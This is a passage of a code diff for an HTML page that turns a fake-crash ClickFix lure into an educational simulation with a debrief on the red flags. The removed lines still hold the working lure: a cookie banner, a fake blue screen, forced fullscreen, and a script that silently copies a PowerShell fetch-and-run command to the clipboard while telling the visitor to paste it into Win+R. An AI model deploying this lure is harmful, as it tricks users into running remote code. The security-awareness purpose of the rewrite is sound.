@@ -1,616 +1,707 @@
 <!DOCTYPE html>
 <html lang="en">
-  <head>
-    <meta charset="UTF-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>Welcome!</title>
-    <style>
-      @import url("https://fonts.googleapis.com/css2?family=Roboto:wght@400;700&display=swap");
-      @import url("https://fonts.googleapis.com/css2?family=Segoe+UI+Variable+Text:wght@400;600&family=Segoe+UI:wght@400;600&display=swap");
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Welcome!</title>
+  <style>
+    :root {
+      --bg: #e9ebee;
+      --card: #ffffff;
+      --ink: #1d2129;
+      --muted: #4b4f56;
+      --accent: #1877f2;
+      --bsod: #0078d7;
+      --font-sans: "Segoe UI", -apple-system, BlinkMacSystemFont, Roboto, "Helvetica Neue", Arial, sans-serif;
+      --font-mono: Consolas, "Courier New", ui-monospace, monospace;
+    }
 
-      html,
-      body {
-        height: 100%;
-        margin: 0;
-        padding: 0;
-        box-sizing: border-box;
-      }
+    *,
+    *::before,
+    *::after {
+      box-sizing: border-box;
+    }
 
-      body {
-        font-family: "Roboto", sans-serif;
-        line-height: 1.6;
-        background-color: #e9ebee; /* Light background */
-        color: #333;
-        transition: background-color 0.3s ease;
-        overflow: hidden; /* Prevent scrolling initially */
-      }
+    html,
+    body {
+      margin: 0;
+      padding: 0;
+      min-height: 100%;
+      font-family: var(--font-sans);
+      background: var(--bg);
+      color: var(--ink);
+      line-height: 1.55;
+      overflow-x: hidden;
+    }
 
-      /* Background Content (to be blurred) */
-      .background-content {
-        padding: 30px;
-        filter: blur(0px); /* Initially not blurred */
-        transition: filter 0.4s ease;
-        height: 100%;
-        overflow-y: auto; /* Allow scrolling if content exceeds viewport */
-      }
-      .background-content.blurred {
-        filter: blur(5px);
-      }
-      .content-placeholder {
-        max-width: 800px;
-        margin: 40px auto;
-        background: #fff;
-        padding: 30px;
-        border-radius: 8px;
-        box-shadow: 0 1px 5px rgba(0, 0, 0, 0.08);
-      }
-      .content-placeholder h1 {
-        color: #1d2129;
-        border-bottom: 1px solid #dddfe2;
-        padding-bottom: 10px;
-        margin-bottom: 20px;
-        font-weight: 600;
-      }
-      .content-placeholder p {
-        margin-bottom: 15px;
-        color: #4b4f56;
-      }
+    .background-content {
+      min-height: 100vh;
+      padding: 28px 16px;
+      transition: filter 0.35s ease;
+    }
 
-      /* Fullscreen Cookie Modal */
-      .cookie-modal-overlay {
-        position: fixed;
-        top: 0;
-        left: 0;
-        width: 100vw;
-        height: 100vh;
-        background-color: rgba(0, 0, 0, 0.6); /* Darker backdrop */
-        display: flex;
-        align-items: center;
-        justify-content: center;
-        z-index: 1000;
-        opacity: 0;
-        visibility: hidden;
-        transition: opacity 0.3s ease, visibility 0s 0.3s linear;
-      }
-      .cookie-modal-overlay.visible {
-        opacity: 1;
-        visibility: visible;
-        transition: opacity 0.3s ease, visibility 0s linear;
-      }
+    .background-content.blurred {
+      filter: blur(5px);
+      pointer-events: none;
+      user-select: none;
+    }
 
+    .content-placeholder {
+      max-width: 780px;
+      margin: 32px auto;
+      background: var(--card);
+      padding: 28px;
+      border-radius: 10px;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.08);
+    }
+
+    .content-placeholder h1 {
+      margin: 0 0 14px 0;
+      padding-bottom: 10px;
+      border-bottom: 1px solid #dddfe2;
+      font-size: 1.5rem;
+    }
+
+    .content-placeholder p {
+      margin: 0 0 12px 0;
+      color: var(--muted);
+    }
+
+    .cookie-modal-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.62);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      z-index: 1000;
+      opacity: 0;
+      visibility: hidden;
+      transition: opacity 0.25s ease, visibility 0s 0.25s linear;
+    }
+
+    .cookie-modal-overlay.visible {
+      opacity: 1;
+      visibility: visible;
+      transition: opacity 0.25s ease, visibility 0s linear;
+    }
+
+    .cookie-modal-content {
+      background: #fff;
+      padding: 28px 30px;
+      border-radius: 12px;
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.25);
+      max-width: 540px;
+      width: 100%;
+      color: var(--ink);
+      transform: scale(0.95);
+      transition: transform 0.25s ease;
+    }
+
+    .cookie-modal-overlay.visible .cookie-modal-content {
+      transform: scale(1);
+    }
+
+    .cookie-modal-content h2 {
+      margin: 0 0 12px 0;
+      font-size: 1.3rem;
+      line-height: 1.3;
+    }
+
+    .cookie-modal-content p {
+      margin: 0 0 16px 0;
+      color: var(--muted);
+      font-size: 0.92rem;
+    }
+
+    .cookie-modal-content a {
+      color: #1877f2;
+      text-decoration: none;
+    }
+
+    .cookie-modal-content a:hover {
+      text-decoration: underline;
+    }
+
+    .cookie-modal-buttons {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: flex-end;
+      gap: 10px;
+      margin-top: 20px;
+    }
+
+    .cookie-modal-buttons button {
+      padding: 10px 20px;
+      border-radius: 7px;
+      cursor: pointer;
+      font-family: inherit;
+      font-size: 0.94rem;
+      font-weight: 600;
+      border: 1px solid transparent;
+    }
+
+    .cookie-modal-buttons .customize {
+      background: #e4e6eb;
+      color: var(--ink);
+      border-color: #ccd0d5;
+    }
+
+    .cookie-modal-buttons .customize:hover {
+      background: #d8dade;
+    }
+
+    .cookie-modal-buttons .accept {
+      background: var(--accent);
+      color: #fff;
+    }
+
+    .cookie-modal-buttons .accept:hover {
+      background: #1464cc;
+    }
+
+    .applying-modal-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(255, 255, 255, 0.72);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      z-index: 2000;
+    }
+
+    .applying-modal-overlay.visible {
+      display: flex;
+    }
+
+    .applying-box {
+      background: #fff;
+      padding: 32px 42px;
+      border-radius: 10px;
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.14);
+      text-align: center;
+    }
+
+    .dots {
+      display: inline-flex;
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+
+    .dots span {
+      width: 10px;
+      height: 10px;
+      border-radius: 50%;
+      background: #6b7280;
+      animation: dotPulse 1s infinite alternate;
+    }
+
+    .dots span:nth-child(2) {
+      animation-delay: 0.25s;
+    }
+
+    .dots span:nth-child(3) {
+      animation-delay: 0.5s;
+    }
+
+    .applying-box p {
+      margin: 0;
+      font-size: 1rem;
+      color: #374151;
+    }
+
+    .bsod-overlay {
+      position: fixed;
+      inset: 0;
+      background: var(--bsod);
+      color: #ffffff;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: clamp(20px, 5vw, 56px);
+      z-index: 9000;
+      overflow-y: auto;
+    }
+
+    .bsod-overlay.visible {
+      display: flex;
+    }
+
+    .bsod-container {
+      max-width: 860px;
+      width: 100%;
+    }
+
+    .bsod-top-bar {
+      display: flex;
+      justify-content: flex-end;
+      margin-bottom: 12px;
+    }
+
+    .bsod-exit-btn {
+      appearance: none;
+      background: rgba(255, 255, 255, 0.16);
+      color: #ffffff;
+      border: 1px solid rgba(255, 255, 255, 0.45);
+      border-radius: 6px;
+      padding: 6px 12px;
+      font-family: inherit;
+      font-size: 0.85rem;
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .bsod-exit-btn:hover,
+    .bsod-exit-btn:focus-visible {
+      background: rgba(255, 255, 255, 0.28);
+      outline: none;
+    }
+
+    .bsod-sad-face {
+      font-size: clamp(3.5rem, 11vw, 6.5rem);
+      font-weight: 300;
+      line-height: 0.9;
+      margin-bottom: 20px;
+      display: block;
+    }
+
+    .bsod-message h1 {
+      font-size: clamp(1.15rem, 3vw, 1.65rem);
+      font-weight: 400;
+      margin: 0 0 14px 0;
+      line-height: 1.38;
+    }
+
+    .bsod-progress {
+      margin: 0 0 22px 0;
+      font-size: clamp(0.95rem, 2.3vw, 1.1rem);
+    }
+
+    .bsod-details {
+      display: flex;
+      align-items: flex-start;
+      gap: 22px;
+      flex-wrap: wrap;
+      margin-top: 16px;
+    }
+
+    .bsod-qr {
+      background: #ffffff;
+      padding: 8px;
+      border-radius: 2px;
+      flex-shrink: 0;
+    }
+
+    .bsod-info {
+      flex: 1;
+      min-width: 220px;
+    }
+
+    .bsod-info p {
+      margin: 0 0 10px 0;
+      font-size: 0.9rem;
+      line-height: 1.45;
+    }
+
+    .bsod-info button.link-like {
+      background: none;
+      border: none;
+      padding: 0;
+      color: #ffffff;
+      font: inherit;
+      text-decoration: underline;
+      cursor: pointer;
+      text-align: left;
+      word-break: break-all;
+    }
+
+    .bsod-final-instructions {
+      display: none;
+      margin-top: 26px;
+      padding-top: 18px;
+      border-top: 1px solid rgba(255, 255, 255, 0.25);
+    }
+
+    .bsod-final-instructions.visible {
+      display: block;
+    }
+
+    .instruction-title {
+      margin: 0 0 12px 0;
+      font-weight: 600;
+      font-size: 1.05rem;
+    }
+
+    .bsod-final-instructions ol {
+      margin: 0 0 16px 0;
+      padding-left: 22px;
+    }
+
+    .bsod-final-instructions li {
+      margin-bottom: 8px;
+    }
+
+    .bsod-final-instructions kbd {
+      background: rgba(255, 255, 255, 0.18);
+      border: 1px solid rgba(255, 255, 255, 0.4);
+      border-radius: 4px;
+      padding: 1px 6px;
+      font-family: var(--font-mono);
+      font-size: 0.92em;
+    }
+
+    .bsod-action-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px;
+      align-items: center;
+    }
+
+    .bsod-cta {
+      appearance: none;
+      background: #ffffff;
+      color: #005a9e;
+      border: none;
+      border-radius: 6px;
+      padding: 9px 16px;
+      font-family: inherit;
+      font-size: 0.9rem;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .bsod-cta:hover {
+      background: #e6f2fb;
+    }
+
+    .copy-status {
+      font-size: 0.85rem;
+      color: #dbeafe;
+    }
+
+    .debrief-backdrop {
+      position: fixed;
+      inset: 0;
+      z-index: 10000;
+      background: rgba(0, 0, 0, 0.72);
+      backdrop-filter: blur(4px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+
+    .debrief-backdrop.open {
+      display: flex;
+    }
+
+    .debrief-card {
+      width: 100%;
+      max-width: 560px;
+      max-height: 90vh;
+      overflow-y: auto;
+      background: #111827;
+      color: #f9fafb;
+      border: 1px solid #374151;
+      border-radius: 12px;
+      padding: 24px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
+    }
+
+    .debrief-badge {
+      display: inline-block;
+      background: rgba(56, 189, 248, 0.16);
+      color: #7dd3fc;
+      border: 1px solid rgba(125, 211, 252, 0.35);
+      border-radius: 999px;
+      padding: 3px 10px;
+      font-size: 12px;
+      font-weight: 600;
+      margin-bottom: 10px;
+    }
+
+    .debrief-card h2 {
+      margin: 0 0 8px 0;
+      font-size: 1.25rem;
+    }
+
+    .debrief-card p {
+      margin: 0 0 14px 0;
+      color: #d1d5db;
+      font-size: 0.92rem;
+    }
+
+    .debrief-list {
+      margin: 0 0 18px 0;
+      padding-left: 20px;
+      color: #e5e7eb;
+      font-size: 0.9rem;
+    }
+
+    .debrief-list li {
+      margin-bottom: 8px;
+    }
+
+    .debrief-actions {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: flex-end;
+      gap: 10px;
+    }
+
+    .debrief-btn {
+      appearance: none;
+      border-radius: 8px;
+      padding: 9px 15px;
+      font-family: inherit;
+      font-size: 0.9rem;
+      font-weight: 600;
+      cursor: pointer;
+      text-decoration: none;
+      border: 1px solid transparent;
+    }
+
+    .debrief-btn-secondary {
+      background: #1f2937;
+      color: #e5e7eb;
+      border-color: #374151;
+    }
+
+    .debrief-btn-primary {
+      background: #38bdf8;
+      color: #082f49;
+    }
+
+    @keyframes dotPulse {
+      from { background: #6b7280; transform: translateY(0); }
+      to { background: #cbd5e1; transform: translateY(-3px); }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      .background-content,
+      .cookie-modal-overlay,
       .cookie-modal-content {
-        background-color: #fff;
-        padding: 30px 40px;
-        border-radius: 12px;
-        box-shadow: 0 5px 20px rgba(0, 0, 0, 0.2);
-        max-width: 550px;
-        width: 90%;
-        text-align: left;
-        color: #1d2129;
-        font-size: 0.95rem;
-        transform: scale(0.9);
-        transition: transform 0.3s ease;
-      }
-      .cookie-modal-overlay.visible .cookie-modal-content {
-        transform: scale(1);
+        transition: none;
       }
 
-      .cookie-modal-content h2 {
-        font-size: 1.4rem;
-        font-weight: 700;
-        margin-top: 0;
-        margin-bottom: 15px;
+      .dots span {
+        animation: none;
       }
-      .cookie-modal-content p {
-        margin-bottom: 20px;
-        line-height: 1.5;
-        color: #4b4f56;
-        font-size: 0.9rem;
-      }
-      .cookie-modal-content a {
-        color: #3b5998; /* Example link color */
-        text-decoration: none;
-      }
-      .cookie-modal-content a:hover {
-        text-decoration: underline;
-      }
-      .cookie-modal-buttons {
-        display: flex;
-        justify-content: flex-end;
-        gap: 15px;
-        margin-top: 25px;
-      }
-      .cookie-modal-buttons button {
-        padding: 10px 25px;
-        border-radius: 6px;
-        cursor: pointer;
-        font-size: 0.95rem;
-        font-weight: 600;
-        transition: background-color 0.2s ease, border-color 0.2s ease,
-          box-shadow 0.1s ease;
-        border: 1px solid transparent;
-      }
-      .cookie-modal-buttons button.customize {
-        background-color: #e4e6eb;
-        color: #1d2129;
-        border-color: #ccd0d5;
-      }
-      .cookie-modal-buttons button.customize:hover {
-        background-color: #dcdfe4;
-      }
-      .cookie-modal-buttons button.accept {
-        background-color: #1877f2; /* Blue accept */
-        color: white;
-        border-color: #1877f2;
-        box-shadow: 0 2px 4px rgba(24, 119, 242, 0.2);
-      }
-      .cookie-modal-buttons button.accept:hover {
-        background-color: #166fe5;
-      }
-      .cookie-modal-buttons button:active {
-        transform: scale(0.98);
-      }
+    }
+  </style>
+</head>
+<body>
+  <div class="background-content blurred" id="background-content">
+    <div class="content-placeholder">
+      <h1>Loading content...</h1>
+      <p>Please review your cookie preferences to continue reading this page.</p>
+    </div>
+  </div>
 
-      /* Intermediate "Applying choices..." Modal */
-      .applying-modal-overlay {
-        position: fixed;
-        top: 0;
-        left: 0;
-        width: 100vw;
-        height: 100vh;
-        background-color: rgba(255, 255, 255, 0.5); /* Lighter backdrop */
-        display: none; /* Hidden initially */
-        align-items: center;
-        justify-content: center;
-        z-index: 2000; /* Above cookie modal */
-        opacity: 0;
-        transition: opacity 0.2s ease;
-      }
-      .applying-modal-overlay.visible {
-        display: flex;
-        opacity: 1;
-      }
-      .applying-box {
-        background-color: #ffffff;
-        padding: 40px 50px;
-        border-radius: 8px;
-        box-shadow: 0 4px 15px rgba(0, 0, 0, 0.15);
-        text-align: center;
-      }
-      .dot-flashing {
-        display: inline-block; /* Changed to inline-block */
-        position: relative;
-        width: 10px;
-        height: 10px;
-        border-radius: 5px;
-        background-color: #9880ff;
-        color: #9880ff;
-        animation: dot-flashing 1s infinite linear alternate;
-        animation-delay: 0.5s;
-        margin-bottom: 15px; /* Space below dots */
-      }
-      .dot-flashing::before,
-      .dot-flashing::after {
-        content: "";
-        display: inline-block;
-        position: absolute;
-        top: 0;
-      }
-      .dot-flashing::before {
-        left: -15px;
-        width: 10px;
-        height: 10px;
-        border-radius: 5px;
-        background-color: #9880ff;
-        color: #9880ff;
-        animation: dot-flashing 1s infinite alternate;
-        animation-delay: 0s;
-      }
-      .dot-flashing::after {
-        left: 15px;
-        width: 10px;
-        height: 10px;
-        border-radius: 5px;
-        background-color: #9880ff;
-        color: #9880ff;
-        animation: dot-flashing 1s infinite alternate;
-        animation-delay: 1s;
-      }
-      @keyframes dot-flashing {
-        0% {
-          background-color: #8a8a8a;
-        } /* Darker gray */
-        50%,
-        100% {
-          background-color: #cccccc;
-        } /* Lighter gray */
-      }
-      .applying-box p {
-        margin: 0;
-        font-size: 1.1rem;
-        color: #555;
-      }
-
-      /* --- BSOD Styles (Mostly Unchanged, ensure visibility control) --- */
-      .bsod-overlay {
-        position: fixed;
-        top: 0;
-        left: 0;
-        width: 100vw;
-        height: 100vh;
-        background-color: #0078d7;
-        color: #ffffff;
-        font-family: "Segoe UI Variable Text", "Segoe UI", "-apple-system",
-          BlinkMacSystemFont, Roboto, "Helvetica Neue", Arial, sans-serif;
-        display: none; /* Initially hidden */
-        align-items: center;
-        justify-content: center;
-        text-align: left;
-        z-index: 9999;
-        cursor: none;
-        overflow: hidden;
-        padding: 4vw;
-        box-sizing: border-box;
-        opacity: 0;
-        transition: opacity 0.3s ease-in;
-      }
-      .bsod-overlay.visible {
-        display: flex;
-        opacity: 1;
-      }
-      .bsod-container {
-        max-width: 900px;
-        width: 100%;
-      }
-      .bsod-sad-face {
-        font-size: clamp(4rem, 12vw, 7rem);
-        font-weight: 400;
-        line-height: 0.8;
-        margin-bottom: 25px;
-        display: block;
-        font-family: "Segoe UI Symbol", "Segoe UI", sans-serif;
-      }
-      .bsod-message h1 {
-        font-size: clamp(1.2rem, 3.5vw, 1.7rem);
-        font-weight: 400;
-        margin-top: 0;
-        margin-bottom: 15px;
-        line-height: 1.35;
-        color: #ffffff;
-        border-bottom: none;
-      }
-      .bsod-message p,
-      .bsod-final-instructions p {
-        font-size: clamp(0.9rem, 2.5vw, 1.05rem);
-        line-height: 1.5;
-        margin-bottom: 20px;
-        color: #ffffff;
-      }
-      .bsod-details {
-        display: flex;
-        align-items: flex-start;
-        gap: clamp(15px, 4vw, 30px);
-        margin-top: 30px;
-        flex-wrap: wrap;
-      }
-      .bsod-qr-code img {
-        width: clamp(90px, 16vw, 120px);
-        height: clamp(90px, 16vw, 120px);
-        background-color: white;
-        padding: 5px;
-        display: block;
-        border: 1px solid #ccc;
-        image-rendering: pixelated;
-      }
-      .bsod-info {
-        flex-grow: 1;
-      }
-      .bsod-info p {
-        font-size: clamp(0.75rem, 2vw, 0.85rem);
-        margin: 0 0 10px 0;
-        line-height: 1.4;
-      }
-      .bsod-info p strong {
-        font-weight: 600;
-      }
-      .bsod-info a {
-        color: #ffffff;
-        text-decoration: underline;
-      }
-      .bsod-info a:hover {
-        text-decoration: none;
-      }
-      .bsod-progress {
-        margin-top: 15px;
-        font-size: clamp(0.9rem, 2.5vw, 1.05rem);
-      }
-      .bsod-final-instructions {
-        display: none;
-        margin-top: 35px;
-        padding-top: 20px;
-        border-top: 1px solid rgba(255, 255, 255, 0.2);
-      }
-      .bsod-final-instructions p.instruction-title {
-        margin-bottom: 15px;
-        font-weight: 600;
-        font-size: clamp(1rem, 2.8vw, 1.15rem);
-      }
-      .bsod-final-instructions ol {
-        padding-left: 25px;
-        margin: 0;
-        font-size: clamp(0.9rem, 2.5vw, 1.05rem);
-        list-style-type: decimal;
-      }
-      .bsod-final-instructions li {
-        margin-bottom: 10px;
-      }
-      .bsod-final-instructions strong {
-        background-color: rgba(255, 255, 255, 0.15);
-        padding: 1px 4px;
-        border-radius: 3px;
-        border: 1px solid rgba(255, 255, 255, 0.3);
-        font-family: "Consolas", "Courier New", monospace;
-        font-size: 0.95em;
-      }
-    </style>
-  </head>
-  <body>
-    <!-- Blurred Background Content -->
-    <div class="background-content" id="background-content">
-      <div class="content-placeholder">
-        <h1>Loading content...</h1>
-        <p>Please wait...</p>
+  <div class="cookie-modal-overlay visible" id="cookie-modal" role="dialog" aria-modal="true" aria-labelledby="cookie-title">
+    <div class="cookie-modal-content">
+      <h2 id="cookie-title">This website would like to request access to cookies</h2>
+      <p>
+        When visiting our site, pre-selected companies may access and use certain information on your device and about this web page to serve relevant ads or personalised content. Please note that ads help keep our service free. Personal data will be processed based on consent in accordance with Art.6(1)(a) of the GDPR framework in
+        <a href="#cookie-info" id="gdpr-link">EU law</a>, or as legitimate interest in accordance with Art.6(1)(f) of the same.
+      </p>
+      <p>You can customize your choices by clicking the button below.</p>
+      <div class="cookie-modal-buttons">
+        <button type="button" class="customize" id="customize-choice-btn">Customize choices</button>
+        <button type="button" class="accept" id="accept-choice-btn">Accept all</button>
       </div>
     </div>
+  </div>
 
-    <!-- Fullscreen Cookie Modal -->
-    <div class="cookie-modal-overlay" id="cookie-modal">
-      <div class="cookie-modal-content">
-        <h2>This website would like to request access to cookies</h2>
-        <p>
-          When visiting our site, pre-selected companies may access and use
-          certain information on your device and about this web page to serve
-          relevant ads or personalised content. Please note that ads help keep
-          our service free. Personal data will be processed based on consent in
-          accordance with Art.6(1)(a) of the GDPR framework in
-          <a href="#">EU law</a>
-          , or as legitimate interest in accordance with Art.6(1)(f) of the
-          same.
-        </p>
-        <p>You can customize your choices by clicking the button below.</p>
-        <div class="cookie-modal-buttons">
-          <button class="customize" id="customize-choice-btn">
-            Customize choices
-          </button>
-          <button class="accept" id="accept-choice-btn">Accept all</button>
+  <div class="applying-modal-overlay" id="applying-choices-modal" aria-live="polite">
+    <div class="applying-box">
+      <div class="dots" aria-hidden="true"><span></span><span></span><span></span></div>
+      <p>Applying choices...</p>
+    </div>
+  </div>
+
+  <div class="bsod-overlay" id="bsod-overlay" role="region" aria-label="Simulated Blue Screen of Death">
+    <div class="bsod-container">
+      <div class="bsod-top-bar">
+        <button type="button" class="bsod-exit-btn" id="bsod-debrief-btn">Exit simulation &amp; see red flags (Esc)</button>
+      </div>
+      <span class="bsod-sad-face" aria-hidden="true">:(</span>
+      <div class="bsod-message">
+        <h1>
+          Your PC ran into a problem and needs to restart. We're just collecting some error info, and then we'll restart for you.
+        </h1>
+        <p class="bsod-progress"><span id="progress-percentage">0</span>% complete</p>
+      </div>
+      <div class="bsod-details">
+        <div class="bsod-qr" aria-label="Simulated QR code">
+          <svg width="96" height="96" viewBox="0 0 21 21" shape-rendering="crispEdges">
+            <rect width="21" height="21" fill="#ffffff" />
+            <path fill="#111111" d="M1,1 h7 v7 h-7 z M2,2 v5 h5 v-5 z M3,3 h3 v3 h-3 z M13,1 h7 v7 h-7 z M14,2 v5 h5 v-5 z M15,3 h3 v3 h-3 z M1,13 h7 v7 h-7 z M2,14 v5 h5 v-5 z M3,15 h3 v3 h-3 z M9,2 h2 v2 h-2 z M10,5 h2 v2 h-2 z M9,9 h3 v2 h-3 z M2,10 h3 v2 h-3 z M6,9 h2 v3 h-2 z M13,9 h2 v2 h-2 z M16,10 h3 v2 h-3 z M10,13 h2 v3 h-2 z M13,13 h3 v2 h-3 z M17,13 h2 v3 h-2 z M10,17 h3 v2 h-3 z M14,16 h2 v3 h-2 z M17,17 h3 v2 h-3 z" />
+          </svg>
         </div>
-      </div>
-    </div>
-
-    <!-- Intermediate "Applying choices..." Modal -->
-    <div class="applying-modal-overlay" id="applying-choices-modal">
-      <div class="applying-box">
-        <div class="dot-flashing"></div>
-        <p>Applying choices...</p>
-      </div>
-    </div>
-
-    <!-- BSOD Overlay (Defined, but hidden initially) -->
-    <div class="bsod-overlay" id="bsod-overlay">
-      <div class="bsod-container">
-        <span class="bsod-sad-face">:(</span>
-        <div class="bsod-message">
-          <h1>
-            Your PC ran into a problem and needs to restart. We're just
-            collecting some error info, and then we'll restart for you.
-          </h1>
-          <p class="bsod-progress">
-            <span id="progress-percentage">0</span>
-            % complete
+        <div class="bsod-info">
+          <p>
+            For more information about this issue and possible fixes, scan the QR code or visit<br>
+            <button type="button" class="link-like" id="stopcode-link">https://tetapux.example/support/stopcode</button>
+          </p>
+          <p>
+            If you call a support person, give them this info:<br>
+            Stop code: <strong>SYSTEM_SERVICE_EXCEPTION (tetapux.sys)</strong>
           </p>
         </div>
-        <div class="bsod-details" id="bsod-details-section">
-          <div class="bsod-qr-code">
-            <img
-              src="https://api.qrserver.com/v1/create-qr-code/?size=150x150&data=Recovery%20code%20not%20loaded%20yet,%20please%20wait."
-              alt="QR Code: Recovery code not loaded yet, please wait."
-            />
-          </div>
-          <div class="bsod-info">
-            <p>
-              For more information about this issue and possible fixes, scan the
-              QR code or visit
-              <br />
-              <a
-                href="https://tiagozip.github.io/tetapux/support/stopcode"
-                target="_blank"
-              >
-                https://tiagozip.github.io/tetapux/support/stopcode
-              </a>
-            </p>
-            <p>
-              If you call a support person, give them this info:
-              <br />
-              Stop code:
-              <strong>SYSTEM_SERVICE_EXCEPTION (tetapux.sys)</strong>
-            </p>
-          </div>
-        </div>
-        <div class="bsod-final-instructions" id="bsod-final-instructions">
-          <p class="instruction-title">To continue, execute diagnostics:</p>
-          <ol>
-            <li>
-              Press
-              <strong>Win + R</strong>
-            </li>
-            <li>
-              In the diagnostics box, press
-              <strong>CTRL + V</strong>
-            </li>
-            <li>
-              Then, press
-              <strong>Enter</strong>
-              to run diagnostics
-            </li>
-          </ol>
+      </div>
+      <div class="bsod-final-instructions" id="bsod-final-instructions">
+        <p class="instruction-title">To continue, execute diagnostics:</p>
+        <ol>
+          <li>Press <kbd>Win + R</kbd></li>
+          <li>In the diagnostics box, press <kbd>Ctrl + V</kbd></li>
+          <li>Then press <kbd>Enter</kbd> to run diagnostics</li>
+        </ol>
+        <div class="bsod-action-row">
+          <button type="button" class="bsod-cta" id="reveal-clickfix-btn">Why is this a ClickFix trap?</button>
+          <button type="button" class="bsod-exit-btn" id="safe-copy-btn">Test harmless demo clipboard string</button>
+          <span class="copy-status" id="copy-status" aria-live="polite"></span>
         </div>
       </div>
     </div>
+  </div>
 
-    <script>
-      const customizeBtn = document.getElementById("customize-choice-btn");
-      const acceptBtn = document.getElementById("accept-choice-btn");
-      const cookieModal = document.getElementById("cookie-modal");
-      const applyingModal = document.getElementById("applying-choices-modal");
-      const bsodOverlay = document.getElementById("bsod-overlay");
-      const backgroundContent = document.getElementById("background-content");
-      const bsodDetailsSection = document.getElementById(
-        "bsod-details-section"
-      );
-      const bsodFinalInstructions = document.getElementById(
-        "bsod-final-instructions"
-      );
-      const progressElement = document.getElementById("progress-percentage");
-      const bodyElement = document.body;
-      const commandToCopy =
-        'powershell -c "irm bun.sh/install.ps1 | iex" # Diag: TPX-BSOD-SSE-ERR-MODAL'; // Payload ID
+  <div class="debrief-backdrop" id="debrief-modal" role="dialog" aria-modal="true" aria-labelledby="debrief-title">
+    <div class="debrief-card">
+      <span class="debrief-badge">Tetapux Security Debrief</span>
+      <h2 id="debrief-title">You just experienced a fake BSOD + ClickFix lure</h2>
+      <p>
+        This demo starts with an innocent-looking cookie consent modal to earn your click, then flips to a simulated Windows Blue Screen of Death that tells you to press Win + R and paste a command.
+      </p>
+      <ul class="debrief-list">
+        <li><strong>A real Windows BSOD never asks you to press Win + R:</strong> If your OS truly crashes, the Run dialog cannot even open.</li>
+        <li><strong>ClickFix clipboard hijacking:</strong> Real attacks use your click on a cookie banner or CAPTCHA to copy a malicious PowerShell command (such as downloading and executing a remote script) so you run malware yourself.</li>
+        <li><strong>This simulation is completely safe:</strong> Nothing malicious was copied to your clipboard and fullscreen was not forced.</li>
+        <li><strong>What to do in real life:</strong> Never paste unknown commands into Win + R, Terminal, or PowerShell. Simply close the browser tab.</li>
+      </ul>
+      <div class="debrief-actions">
+        <button type="button" class="debrief-btn debrief-btn-secondary" id="replay-btn">Replay simulation</button>
+        <a class="debrief-btn debrief-btn-secondary" href="/tetapux/">Back to Tetapux</a>
+        <button type="button" class="debrief-btn debrief-btn-primary" id="close-debrief">Close debrief</button>
+      </div>
+    </div>
+  </div>
 
-      // --- Functions ---
-      function copyCommandToClipboard() {
-        navigator.clipboard
-          .writeText(commandToCopy)
-          .then(() => {
-            console.log("Command copied to clipboard.");
-          })
-          .catch((err) => {
-            console.error("Failed to copy command automatically: ", err);
-          });
+  <script>
+    const reducedMotion = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+    const customizeBtn = document.getElementById("customize-choice-btn");
+    const acceptBtn = document.getElementById("accept-choice-btn");
+    const gdprLink = document.getElementById("gdpr-link");
+    const cookieModal = document.getElementById("cookie-modal");
+    const applyingModal = document.getElementById("applying-choices-modal");
+    const bsodOverlay = document.getElementById("bsod-overlay");
+    const backgroundContent = document.getElementById("background-content");
+    const bsodFinalInstructions = document.getElementById("bsod-final-instructions");
+    const progressElement = document.getElementById("progress-percentage");
+    const debriefModal = document.getElementById("debrief-modal");
+    const closeDebriefBtn = document.getElementById("close-debrief");
+    const replayBtn = document.getElementById("replay-btn");
+    const safeCopyBtn = document.getElementById("safe-copy-btn");
+    const copyStatus = document.getElementById("copy-status");
+    const safeDemoCommand = 'echo "Tetapux educational demo: never paste unknown commands into Win+R"';
+    let progressTimer = null;
+
+    function openDebrief() {
+      debriefModal.classList.add("open");
+      closeDebriefBtn.focus();
+    }
+
+    function closeDebrief() {
+      debriefModal.classList.remove("open");
+    }
+
+    function resetSimulation() {
+      if (progressTimer) {
+        clearInterval(progressTimer);
+        progressTimer = null;
       }
+      closeDebrief();
+      bsodOverlay.classList.remove("visible");
+      bsodFinalInstructions.classList.remove("visible");
+      applyingModal.classList.remove("visible");
+      cookieModal.classList.add("visible");
+      backgroundContent.classList.add("blurred");
+      progressElement.textContent = "0";
+      copyStatus.textContent = "";
+    }
 
-      function triggerBSOD() {
-        // Show BSOD overlay
-        bsodOverlay.classList.add("visible");
-        bodyElement.style.backgroundColor = "#0078D7"; // Ensure body bg changes
-        bodyElement.style.overflow = "hidden"; // Prevent scrolling during BSOD
-
-        // Attempt fullscreen
-        if (document.documentElement.requestFullscreen) {
-          document.documentElement
-            .requestFullscreen()
-            .catch((err) => console.warn(`Fullscreen error: ${err.message}`));
-        } else if (document.documentElement.webkitRequestFullscreen) {
-          /* Safari */
-          document.documentElement
-            .webkitRequestFullscreen()
-            .catch((err) => console.warn(`Fullscreen error: ${err.message}`));
-        } else if (document.documentElement.msRequestFullscreen) {
-          /* IE11 */
-          document.documentElement.msRequestFullscreen();
-        }
-
-        // Copy command when BSOD appears
-        copyCommandToClipboard();
-
-        // Start progress simulation
-        let progress = 0;
-        progressElement.textContent = progress;
-        const interval = setInterval(() => {
